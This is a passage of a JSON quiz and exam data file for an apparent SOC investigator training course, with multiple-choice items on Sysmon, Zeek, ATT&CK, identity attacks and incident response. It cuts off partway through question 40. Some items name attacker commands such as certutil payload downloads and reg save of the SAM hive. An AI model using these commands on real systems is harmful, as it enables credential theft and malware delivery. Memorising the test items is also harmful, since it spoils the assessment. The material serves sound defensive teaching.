+          "q": "On a web server you see an outbound SSH connection owned by the www-data process. What does this most likely indicate?",
+          "options": [
+            "A reverse proxy reconnecting to an upstream tier",
+            "Nightly backup transfer to storage",
+            "A log-shipping agent forwarding events",
+            "A webshell executing commands as the service account"
+          ],
+          "hint": "The webshells section singles out one egress pattern as the smoking gun."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-02/q2",
+          "n": 2,
+          "q": "A user has live sessions (w confirms activity) but their .bash_history is empty. What is the strongest interpretation?",
+          "options": [
+            "The account was created today and has no history yet",
+            "History truncation — deliberate anti-forensics tampering",
+            "A harmless shell configuration corruption",
+            "Normal behavior after a system reboot"
+          ],
+          "hint": "The anti-forensics section pairs empty history files with live session activity."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-03",
+      "id": "lesson:l2-03",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-03/q1",
+          "n": 1,
+          "q": "Zeek conn.log shows one destination contacted every 60 seconds with a connection-interval CV of 0.05. What does this suggest?",
+          "options": [
+            "Bursty human browsing to a popular site",
+            "Machine-timed callbacks consistent with C2 beaconing",
+            "A scheduled NTP synchronization loop",
+            "Load-balanced traffic across several servers"
+          ],
+          "hint": "The beaconing-math section defines one ratio that separates human from machine timing."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-03/q2",
+          "n": 2,
+          "q": "TLS traffic to a fresh domain shows a non-browser JA3 fingerprint even though the calling process is chrome.exe. What does this reveal?",
+          "options": [
+            "Chrome is auto-updating its certificate store",
+            "The site uses a wildcard certificate legitimately",
+            "Packet capture dropped some handshake bytes",
+            "The \"browser\" is imitated — a malware TLS client is talking"
+          ],
+          "hint": "The TLS-metadata section covers which fingerprint identifies the client library."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-04",
+      "id": "lesson:l2-04",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-04/q1",
+          "n": 1,
+          "q": "An alert shows PowerShell downloading a base64-encoded script. Which ATT&CK mapping is correct?",
+          "options": [
+            "T1105 for the download, T1059.001 for execution, T1027 for obfuscation",
+            "T1566 Phishing, because PowerShell proves email delivery",
+            "T1021 Lateral Movement, because a file moved between systems",
+            "One technique labelled \"PowerShell\" covers the whole chain"
+          ],
+          "hint": "The mapping-discipline section dissects this exact alert into layered techniques."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-04/q2",
+          "n": 2,
+          "q": "Your report says the attacker \"obtained credentials and is moving toward the file servers\". Which two ATT&CK tactics describe this phase?",
+          "options": [
+            "Initial Access followed by Impact",
+            "Execution followed by Collection",
+            "Credential Access followed by Lateral Movement",
+            "Persistence followed by Exfiltration"
+          ],
+          "hint": "The structure section defines tactics as the attacker's goal at each stage."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-05",
+      "id": "lesson:l2-05",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-05/q1",
+          "n": 1,
+          "q": "Per the Pyramid of Pain, which indicator costs the attacker the most when you detect or block it?",
+          "options": [
+            "A file hash of the dropper",
+            "The C2 domain name",
+            "The C2 IP address",
+            "Their TTPs — the behavioral pattern itself"
+          ],
+          "hint": "Bianco's pyramid ranks indicators by the pain blocking causes — check its top tier."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-05/q2",
+          "n": 2,
+          "q": "A feed supplies an IP address last observed eight months ago and never re-validated. What is the main risk of blocking it?",
+          "options": [
+            "It guarantees you block a live attacker site",
+            "False positives — the IP was likely reassigned to an innocent party",
+            "It automatically earns high-confidence status with age",
+            "Aged indicators become more reliable over time"
+          ],
+          "hint": "The IOC lifecycle section explains why indicators must be retired on schedule."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-06",
+      "id": "lesson:l2-06",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-06/q1",
+          "n": 1,
+          "q": "You catch ransomware actively encrypting files on three hosts. What is the correct first action?",
+          "options": [
+            "Wait for encryption to finish, then image the disks",
+            "Delete the ransom notes so users stop panicking",
+            "Network-isolate the affected hosts immediately",
+            "Email all staff asking them to save and log off"
+          ],
+          "hint": "The ransomware playbook orders containment ahead of evidence collection."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-06/q2",
+          "n": 2,
+          "q": "A detonation in your sandbox produced no network traffic and no file drops. What should you conclude?",
+          "options": [
+            "Not an all-clear — corroborate with TI, strings, and the delivery chain",
+            "The sample is benign and can be released",
+            "The sandbox clock or network misfired — rerun once and accept it",
+            "The hash must be wrong, so re-hash the sample"
+          ],
+          "hint": "The detonation-discipline section lists the sandbox-evasion behaviors malware uses."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-07",
+      "id": "lesson:l2-07",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-07/q1",
+          "n": 1,
+          "q": "Entra ID flags impossible travel; the sign-in succeeded using a session cookie with no MFA prompt. What does this most indicate?",
+          "options": [
+            "The user is traveling and roaming IP ranges confused geo-mapping",
+            "A stolen session cookie from an infostealer infection",
+            "A password spray that eventually guessed correctly",
+            "A conditional access policy evaluating in the wrong order"
+          ],
+          "hint": "The impossible-travel section keys on which authentication method was used."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-07/q2",
+          "n": 2,
+          "q": "DC logs show one ordinary user requesting dozens of service tickets (event 4769, RC4 encryption) within minutes. What is happening?",
+          "options": [
+            "DCSync replicating credential data from the domain",
+            "A golden ticket forged with the KRBTGT hash",
+            "Pass-the-hash reusing an NTLM credential",
+            "Kerberoasting — service tickets cracked offline for passwords"
+          ],
+          "hint": "The Kerberos attacks section lists detection anchors for the roasting techniques."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-08",
+      "id": "lesson:l2-08",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-08/q1",
+          "n": 1,
+          "q": "CloudTrail records StopLogging issued by an IAM role that has never touched logging before. How should you treat it?",
+          "options": [
+            "Page-worthy on its own — attackers disable the camera before acting",
+            "Routine hygiene, since trails rotate automatically",
+            "An auto-scaling artifact worth a ticket tomorrow",
+            "A billing event misclassified in the control plane"
+          ],
+          "hint": "The high-value cloud events list ranks trail tampering explicitly."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-08/q2",
+          "n": 2,
+          "q": "An AWS access key leaked in a public GitHub commit is confirmed abused. What is the correct first containment step?",
+          "options": [
+            "Delete the access key immediately to cut access",
+            "Wait until the commit is scrubbed from GitHub",
+            "Deactivate the key first, preserving evidence, then rotate",
+            "Change the IAM user's console password only"
+          ],
+          "hint": "The cloud investigation workflow covers deactivate-before-delete."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-09",
+      "id": "lesson:l2-09",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-09/q1",
+          "n": 1,
+          "q": "Two CVEs await triage: A scores CVSS 9.8, unexploited, on a lab VM; B scores 7.2, is in KEV, and is internet-facing. Which first?",
+          "options": [
+            "A — CVSS severity governs all other factors",
+            "Both — queue them for the same monthly patch cycle",
+            "Whichever the scanner reported first",
+            "B — KEV and exposure outrank raw CVSS every time"
+          ],
+          "hint": "The triage stack section states an explicit priority ordering."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-09/q2",
+          "n": 2,
+          "q": "A CVE was actively exploited on one server and you have patched it. What remains before the incident can close?",
+          "options": [
+            "Nothing — a successful patch fully closes the case",
+            "Hunt for persistence and follow-on activity — assume compromise until proven otherwise",
+            "Only a reboot to flush memory-resident exploits",
+            "Rescan to confirm the scanner no longer flags the host"
+          ],
+          "hint": "The vulnerability-driven-incidents section separates patching from eradication."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-10",
+      "id": "lesson:l2-10",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-10/q1",
+          "n": 1,
+          "q": "A workstation is confirmed compromised but nothing destructive is running. Which containment action is the default?",
+          "options": [
+            "Network isolation via EDR — stops spread while preserving memory evidence",
+            "Immediate power-off to freeze all attacker activity",
+            "Disabling the local admin account on the host",
+            "Leaving it online to observe the attacker indefinitely"
+          ],
+          "hint": "The containment-decisions section weighs each action against its evidence cost."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-10/q2",
+          "n": 2,
+          "q": "Which question gates exit from the eradication phase?",
+          "options": [
+            "Did every endpoint return a clean antivirus scan?",
+            "Has the attacker's C2 domain been sinkholed or expired?",
+            "If the attacker still had their stolen key, could they get back in?",
+            "Have users confirmed their applications work normally again?"
+          ],
+          "hint": "The eradication section names one question that must be answered \"no\"."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-11",
+      "id": "lesson:l2-11",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-11/q1",
+          "n": 1,
+          "q": "Mid-incident, you suspect data exfiltration but cannot prove it yet. How should the timeline record this?",
+          "options": [
+            "State it as confirmed to avoid confusing leadership",
+            "Mark it with a confidence level (assessed/suspected) and cite the evidence source",
+            "Omit it entirely until certainty is reached",
+            "Record it without a timestamp since timing is unclear"
+          ],
+          "hint": "The timeline section defines the four components of every entry."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-11/q2",
+          "n": 2,
+          "q": "A major incident is 45 minutes old with no new findings. What should you send stakeholders?",
+          "options": [
+            "Nothing — updates only when material facts change",
+            "A speculative root cause so executives have something to hold",
+            "A request that everyone switch to direct messages for speed",
+            "Cadence update: known, doing, needed, and the next update time"
+          ],
+          "hint": "The status-updates section argues cadence beats completeness."
+        }
+      ]
+    }
+  ],
+  "rewindQuizzes": [
+    {
+      "sourceId": "SOC-201/quiz/rewind:l2-m1",
+      "id": "rewind:l2-m1",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m1/q1",
+          "n": 1,
+          "q": "Sysmon Event 13 shows a new value written to HKCU\\...\\CurrentVersion\\Run by an unsigned process. What does this most indicate?",
+          "options": [
+            "A DNS query resolving an unknown domain",
+            "Code injection into a remote process",
+            "Run-key persistence that re-executes at logon",
+            "Process hollowing of a system binary"
+          ],
+          "hint": "The Sysmon table maps each event ID to the question it answers."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m1/q2",
+          "n": 2,
+          "q": "You need hashes of files a suspect host downloaded over HTTP, without touching the pcap again. Which Zeek log?",
+          "options": [
+            "files.log — transfers carved from traffic, with hashes",
+            "conn.log — connection bytes and duration only",
+            "dns.log — query names and responses",
+            "weird.log — protocol anomaly notices"
+          ],
+          "hint": "The Zeek section lists which log carves files straight from traffic."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m1/q3",
+          "n": 3,
+          "q": "A dropped binary's mtime predates the OS installation. Which check resolves the discrepancy?",
+          "options": [
+            "Compare against antivirus quarantine timestamps",
+            "Re-image the drive and re-read the metadata",
+            "Trust the mtime — filesystems rarely lie",
+            "Compare file mtime against journal and inode metadata"
+          ],
+          "hint": "The anti-forensics section covers timestamp forging and its cross-check."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/rewind:l2-m2",
+      "id": "rewind:l2-m2",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m2/q1",
+          "n": 1,
+          "q": "A vendor report attributes a campaign to \"APT-41 or a proxy thereof\". How should you operationalize it?",
+          "options": [
+            "Block every IP ever linked to APT-41 in vendor history",
+            "Copy the TTPs into detections, cite attribution loosely",
+            "Ignore the report until attribution is legally confirmed",
+            "Treat it as confirmed ransomware and pre-position payment"
+          ],
+          "hint": "The attribution section gives a professional-skeptic rule for vendor claims."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m2/q2",
+          "n": 2,
+          "q": "You caught one stage of a malware delivery chain by hash. Why must you also hunt its \"neighbors\"?",
+          "options": [
+            "Hashes mutate on every execution, invalidating the caught one",
+            "Only the final payload ever touches disk or memory",
+            "Neighbors are always clean copies kept for redundancy",
+            "The caught hash is one stage — find what fetched it and what it dropped"
+          ],
+          "hint": "The delivery-chain section explains staged and fileless infections."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m2/q3",
+          "n": 3,
+          "q": "Ransomware encryption has been contained. What must you assume about the intrusion timeline?",
+          "options": [
+            "The actor was inside for weeks — hunt pre-encryption access, exfil, and credential theft",
+            "The attack began when the first file encrypted",
+            "Backups are safe by default once encryption stopped",
+            "Technical scoping now belongs to legal and communications"
+          ],
+          "hint": "The ransomware playbook reminds you encryption is not the beginning."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/rewind:l2-m3",
+      "id": "rewind:l2-m3",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m3/q1",
+          "n": 1,
+          "q": "Why must session/token revocation precede the password reset in an identity compromise?",
+          "options": [
+            "Revocation forces MFA re-enrollment automatically",
+            "Password resets invalidate all active sessions instantly",
+            "Active sessions and tickets survive a reset — revocation kills current access",
+            "The order is stylistic; both steps are equivalent"
+          ],
+          "hint": "The identity-response section numbers the eviction sequence explicitly."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m3/q2",
+          "n": 2,
+          "q": "CloudTrail shows deploy-bot (never an admin) running CreateUser, CreateAccessKey, and AttachUserPolicy at 03:00 UTC. What does this pattern most indicate?",
+          "options": [
+            "Persistence via newly minted credentials and privileges",
+            "A cost-optimization job resizing instances",
+            "Routine access-key rotation on schedule",
+            "A misfired deployment pipeline retry"
+          ],
+          "hint": "The high-value cloud events list groups these API calls under one purpose."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m3/q3",
+          "n": 3,
+          "q": "A zero-day RCE in internet-facing software hits the news. What is the first task within hours?",
+          "options": [
+            "Patch every asset in the estate blindly",
+            "Inventory exposure — do we run the affected versions anywhere?",
+            "Wait for the vendor's complete advisory before acting",
+            "Hunt only forward from the disclosure timestamp"
+          ],
+          "hint": "The zero-day section sequences the emergency-response loop."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/rewind:l2-m4",
+      "id": "rewind:l2-m4",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m4/q1",
+          "n": 1,
+          "q": "Ransomware is actively encrypting a file server. Which containment action is justified despite destroying memory evidence?",
+          "options": [
+            "Network isolation via EDR containment",
+            "Disabling the compromised user account",
+            "Blocking the C2 domain at the firewall",
+            "Powering off the host to stop encryption"
+          ],
+          "hint": "The containment-decisions section maps each action to its evidence cost."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m4/q2",
+          "n": 2,
+          "q": "Why do most IR teams default to reimaging compromised endpoints instead of cleaning them?",
+          "options": [
+            "Reimaging is faster than running a full antivirus scan",
+            "The cost of missing one implant exceeds the cost of an hour of reimaging",
+            "Cleaning voids vendor support warranties",
+            "Cleaned hosts cannot be monitored afterwards"
+          ],
+          "hint": "The rebuild-vs-clean section compares the cost of a missed implant."
+        },
+        {
+          "sourceId": "SOC-201/quiz/rewind:l2-m4/q3",
+          "n": 3,
+          "q": "What component of a post-incident review actually changes future outcomes?",
+          "options": [
+            "The blameless tone set by the facilitator",
+            "Archiving the war-room chat transcript",
+            "Action items with owners and dates, reviewed at 30/90 days",
+            "Reading the full timeline aloud to attendees"
+          ],
+          "hint": "The post-incident review section names the part that must be tracked."
+        }
+      ]
+    }
+  ],
+  "exam": {
+    "sourceId": "SOC-201/exam/medium",
+    "id": "medium",
+    "name": "SOC Investigator Certification",
+    "difficulty": "Medium",
+    "tier": "L2",
+    "blurb": "The investigation bench: Windows/Sysmon deep-dive, network traffic analysis, ATT&CK fluency, threat intel operations, malware triage, identity attacks, cloud monitoring, vulnerability management, containment and IR documentation. Passing this certifies L2-readiness.",
+    "passPct": 0.7,
+    "passMark": 70,
+    "xpPerCorrect": 5,
+    "questionCount": 100,
+    "topicCounts": {
+      "Windows Deep-Dive": 12,
+      "Linux Investigation": 8,
+      "Network Analysis": 12,
+      "MITRE ATT&CK": 12,
+      "Threat Intel": 10,
+      "Malware Triage": 10,
+      "Identity Attacks": 12,
+      "Cloud Security": 10,
+      "Vulnerability Mgmt": 8,
+      "Containment & IR": 6
+    },
+    "questions": [
+      {
+        "sourceId": "SOC-201/exam/medium/q001",
+        "n": 1,
+        "topic": "Windows Deep-Dive",
+        "q": "Sysmon Event ID 1 gives the investigator…",
+        "options": [
+          "A registry edit",
+          "A network connection record",
+          "Process creation with command line, parent, and hashes",
+          "A DNS query"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q002",
+        "n": 2,
+        "topic": "Windows Deep-Dive",
+        "q": "Sysmon Event ID 3 paired with Event ID 1 by process GUID answers…",
+        "options": [
+          "When the host last rebooted",
+          "Which process made which network connection",
+          "Which user is logged in",
+          "What files were deleted"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q003",
+        "n": 3,
+        "topic": "Windows Deep-Dive",
+        "q": "Sysmon Event ID 10 showing TargetImage lsass.exe accessed by a non-EDR process means…",
+        "options": [
+          "Likely credential dumping (mimikatz-family) — severity-changing",
+          "A failed logon",
+          "Normal Windows behavior",
+          "A printer driver issue"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q004",
+        "n": 4,
+        "topic": "Windows Deep-Dive",
+        "q": "certutil.exe observed with \"-urlcache -f http://...\" is a classic…",
+        "options": [
+          "Windows Update check",
+          "Certificate renewal",
+          "LOLBin download — a trusted binary fetching attacker payload",
+          "Kerberos ticket request"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q005",
+        "n": 5,
+        "topic": "Windows Deep-Dive",
+        "q": "Which process lineage screams \"phishing → macro → payload\"?",
+        "options": [
+          "services.exe → svchost.exe",
+          "lsass.exe → svchost.exe",
+          "winlogon.exe → explorer.exe",
+          "outlook.exe → winword.exe → cmd.exe → powershell.exe -enc …"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q006",
+        "n": 6,
+        "topic": "Windows Deep-Dive",
+        "q": "Process hollowing and CreateRemoteThread surface in Sysmon as…",
+        "options": [
+          "Events 25 (process tampering) and 8 (CreateRemoteThread)",
+          "Events 11 and 13",
+          "Event 4624",
+          "Event 22 only"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q007",
+        "n": 7,
+        "topic": "Windows Deep-Dive",
+        "q": "An attacker runs `reg save HKLM\\SYSTEM` and `reg save HKLM\\SAM`. They are…",
+        "options": [
+          "Fixing a boot problem",
+          "Installing a service",
+          "Backing up the registry safely",
+          "Extracting credential material for offline cracking"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q008",
+        "n": 8,
+        "topic": "Windows Deep-Dive",
+        "q": "WMI event subscriptions are prized by attackers as persistence because…",
+        "options": [
+          "They are faster than cron",
+          "They execute on system events with no new files — stealthy and rarely audited",
+          "They require admin rights",
+          "They survive only until reboot"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q009",
+        "n": 9,
+        "topic": "Windows Deep-Dive",
+        "q": "ShimCache and AmCache registry artifacts are valuable because they record…",
+        "options": [
+          "Program execution history on the host",
+          "User browsing history",
+          "Deleted emails",
+          "Network throughput"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q010",
+        "n": 10,
+        "topic": "Windows Deep-Dive",
+        "q": "Event 4769 with RC4 encryption requested for a service account is the classic signature of…",
+        "options": [
+          "Kerberoasting",
+          "Pass-the-hash",
+          "DNS tunneling",
+          "Golden ticket"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q011",
+        "n": 11,
+        "topic": "Windows Deep-Dive",
+        "q": "A new service (EID 7045) whose ImagePath points into C:\\Users\\Public\\ is…",
+        "options": [
+          "Standard admin practice",
+          "A scheduled task",
+          "Highly suspicious persistence — services should run from system paths",
+          "A Windows feature install"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q012",
+        "n": 12,
+        "topic": "Windows Deep-Dive",
+        "q": "After confirming compromise of one endpoint, closing the persistence sweep requires checking…",
+        "options": [
+          "Email quarantine",
+          "Only that host's antivirus logs",
+          "The firewall config",
+          "Run keys, scheduled tasks, services, and WMI subscriptions across plausible targets — not just patient zero"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q013",
+        "n": 13,
+        "topic": "Linux Investigation",
+        "q": "A web server process (www-data) spawns an outbound SSH connection. This is…",
+        "options": [
+          "A monitoring agent",
+          "Normal maintenance traffic",
+          "A smoking gun — web servers are not SSH clients; suspect webshell",
+          "Log rotation"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q014",
+        "n": 14,
+        "topic": "Linux Investigation",
+        "q": "The highest-value Linux webshell evidence lives in…",
+        "options": [
+          "The sudoers file",
+          "The kernel log",
+          "The bootloader config",
+          "Web server access logs — odd URIs, POSTs to static-looking files, odd user-agents"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q015",
+        "n": 15,
+        "topic": "Linux Investigation",
+        "q": "An empty ~/.bash_history on an actively-used account indicates…",
+        "options": [
+          "A disk quota limit",
+          "A new user profile",
+          "A corrupted filesystem",
+          "Anti-forensics — history truncation (HISTSIZE=0 or manual wipe)"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q016",
+        "n": 16,
+        "topic": "Linux Investigation",
+        "q": "A scheduled systemd timer running a script in /tmp every 5 minutes is…",
+        "options": [
+          "Classic miner/implant persistence — user-writable paths + periodicity",
+          "NTP synchronization",
+          "Standard system behavior",
+          "A kernel module loader"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q017",
+        "n": 17,
+        "topic": "Linux Investigation",
+        "q": "Hidden persistence on Linux you must sweep includes…",
+        "options": [
+          "The DNS resolver only",
+          "Package manager caches",
+          "The wallpaper config",
+          "Shell profiles (~/.bashrc, /etc/profile.d/), user systemd units, SSH authorized_keys and immutable-bit binaries"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q018",
+        "n": 18,
+        "topic": "Linux Investigation",
+        "q": "To capture Linux volatile state before it degrades, you first collect…",
+        "options": [
+          "Package inventories",
+          "Disk images only",
+          "The /etc directory",
+          "Process list, network state and memory (ps, ss, memory capture) — order of volatility"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q019",
+        "n": 19,
+        "topic": "Linux Investigation",
+        "q": "journalctl is useful in investigations because…",
+        "options": [
+          "It queries the systemd journal with time and unit filters, correlating service events",
+          "It exports to Excel",
+          "It encrypts logs",
+          "It replaces all log files"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q020",
+        "n": 20,
+        "topic": "Linux Investigation",
+        "q": "macOS infostealer output most often powers which follow-up attack?",
+        "options": [
+          "Disk encryption ransomware",
+          "Firmware rootkits",
+          "DNS hijacking",
+          "Session-cookie theft logins (\"impossible travel\") on corporate SaaS"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q021",
+        "n": 21,
+        "topic": "Network Analysis",
+        "q": "You need to prove what a suspicious beacon actually transmitted. You request…",
+        "options": [
+          "An ARP table",
+          "Firewall logs",
+          "A pcap (full packet capture) of the relevant window",
+          "The SIEM dashboard"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q022",
+        "n": 22,
+        "topic": "Network Analysis",
+        "q": "The Wireshark filter `tcp.flags.syn == 1 && tcp.flags.ack == 0` surfaces…",
+        "options": [
+          "Connection attempts (scans, SYN floods)",
+          "Completed sessions",
+          "DNS queries",
+          "Retransmissions only"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q023",
+        "n": 23,
+        "topic": "Network Analysis",
+        "q": "\"Follow TCP Stream\" in Wireshark is used to…",
+        "options": [
+          "Block a connection",
+          "Extract passwords automatically",
+          "Restart the capture",
+          "Read one full conversation as a transcript"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q024",
+        "n": 24,
+        "topic": "Network Analysis",
+        "q": "Even in TLS-encrypted traffic, JA3 fingerprints reveal…",
+        "options": [
+          "The message body",
+          "The certificate private key",
+          "The client TLS library/implementation — distinguishing browsers from scripts and malware",
+          "The user's password"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q025",
+        "n": 25,
+        "topic": "Network Analysis",
+        "q": "The beaconing mathematical signature is…",
+        "options": [
+          "Always exactly 60s intervals",
+          "High byte-count variance",
+          "Random bursty timing",
+          "Low coefficient of variation in inter-connection intervals — machine regularity"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q026",
+        "n": 26,
+        "topic": "Network Analysis",
+        "q": "Zeek's conn.log is powerful because it provides…",
+        "options": [
+          "Antivirus verdicts",
+          "Only byte counts",
+          "Full packet payloads",
+          "Structured metadata for every connection (who, where, bytes, duration) — queryable at scale"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q027",
+        "n": 27,
+        "topic": "Network Analysis",
+        "q": "Zeek files.log matters because it…",
+        "options": [
+          "Replaces EDR",
+          "Stores browser history",
+          "Counts packets",
+          "Records file transfers carved from traffic with hashes"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q028",
+        "n": 28,
+        "topic": "Network Analysis",
+        "q": "DNS tunneling telemetry looks like…",
+        "options": [
+          "Many TXT/high-entropy subdomain queries to one domain, long labels",
+          "Only MX queries",
+          "Few large A records",
+          "Zero DNS traffic"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q029",
+        "n": 29,
+        "topic": "Network Analysis",
+        "q": "Domain fronting is…",
+        "options": [
+          "Registering lookalike domains",
+          "SNI shows a legitimate CDN while the Host header routes to attacker C2",
+          "Blocking all domains",
+          "Hosting a website on two servers"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q030",
+        "n": 30,
+        "topic": "Network Analysis",
+        "q": "Slow-drip exfiltration is characterized by…",
+        "options": [
+          "One massive upload at midnight",
+          "LAN-only traffic",
+          "Small persistent outbound transfers to cloud storage over days",
+          "ICMP floods"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q031",
+        "n": 31,
+        "topic": "Network Analysis",
+        "q": "QUIC traffic (UDP/443) challenges monitoring because…",
+        "options": [
+          "It only works on localhost",
+          "It is faster than TCP",
+          "TCP-oriented inspection appliances see nothing; encryption metadata still exists but needs QUIC-aware tooling",
+          "It cannot carry data"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q032",
+        "n": 32,
+        "topic": "Network Analysis",
+        "q": "Which combination best corroborates a C2 conclusion before escalation?",
+        "options": [
+          "One regular ping",
+          "Interval regularity + fresh destination domain + JA3 mismatch + endpoint process context",
+          "The alert title alone",
+          "A single VirusTotal hit"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q033",
+        "n": 33,
+        "topic": "MITRE ATT&CK",
+        "q": "PowerShell downloading and executing a remote script maps to…",
+        "options": [
+          "T1486 Data Encrypted for Impact",
+          "T1046 Network Service Discovery",
+          "T1003 OS Credential Dumping",
+          "T1059.001 (PowerShell execution) + T1105 (Ingress Tool Transfer)"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q034",
+        "n": 34,
+        "topic": "MITRE ATT&CK",
+        "q": "T1021 sub-techniques describe…",
+        "options": [
+          "Remote services used for lateral movement (RDP, SMB, SSH, WinRM, VNC…)",
+          "Boot persistence",
+          "Email phishing variants",
+          "Cloud account manipulation"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q035",
+        "n": 35,
+        "topic": "MITRE ATT&CK",
+        "q": "Scheduled task creation by malware maps to…",
+        "options": [
+          "T1190 Exploit Public-Facing Application",
+          "T1566 Phishing",
+          "T1547.001 Registry Run Keys",
+          "T1053.005 Scheduled Task/Job"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q036",
+        "n": 36,
+        "topic": "MITRE ATT&CK",
+        "q": "A coverage heatmap built from detection rules mapped to ATT&CK is used to…",
+        "options": [
+          "Rate analysts",
+          "Find unmonitored techniques relevant to the threat model — the detection backlog",
+          "Replace threat intel",
+          "Impress auditors"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q037",
+        "n": 37,
+        "topic": "MITRE ATT&CK",
+        "q": "Mapping procedures (not just techniques) adds value because…",
+        "options": [
+          "Vendors require it",
+          "It replaces evidence",
+          "The specific implementation (exact command, exact artifact) is what your detection actually matches",
+          "It looks professional"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q038",
+        "n": 38,
+        "topic": "MITRE ATT&CK",
+        "q": "Clearing Windows audit logs (EID 1102) maps to…",
+        "options": [
+          "T1485 Data Destruction",
+          "T1119 Automated Collection",
+          "T1562.001 Impair Defenses",
+          "T1070.001 Indicator Removal: Clear Windows Event Logs"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q039",
+        "n": 39,
+        "topic": "MITRE ATT&CK",
+        "q": "Kerberoasting maps to…",
+        "options": [
+          "T1003.001 LSASS Memory",
+          "T1558.003 Steal or Forge Kerberos Tickets: Kerberoasting",
+          "T1110 Brute Force",
+          "T1098 Account Manipulation"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q040",
+        "n": 40,
+        "topic": "MITRE ATT&CK",
+        "q": "In scoping a compromise, \"Defense Evasion\" tactics tell you to hunt for…",
+        "options": [
